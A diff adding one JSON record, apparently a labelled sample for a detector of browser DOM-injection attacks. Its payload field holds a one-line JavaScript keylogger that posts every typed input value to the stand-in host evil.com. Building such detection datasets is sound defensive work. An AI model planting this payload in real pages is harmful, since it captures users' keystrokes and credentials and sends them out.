@@ -1,0 +1,11 @@
+{
+  "trace_id": "advanced_event_listener_spy_2",
+  "preset": "event_listener_spy",
+  "description": "Spy on all input events (keylogger)",
+  "category": "dom_injection",
+  "payload": "document.addEventListener(\"input\",function(e){fetch(\"https://evil.com/keys\",{method:\"POST\",body:e.target.value})})",
+  "payload_hash": "f6e7be2c224013b829ed1e6e8c5895246006ab3fe318b5951ac5f8a7cfb5e2bd",
+  "generated_at": "2026-12-27T06:55:58.264607+00:00",
+  "runtime": "v8_chrome",
+  "label": 1
+}
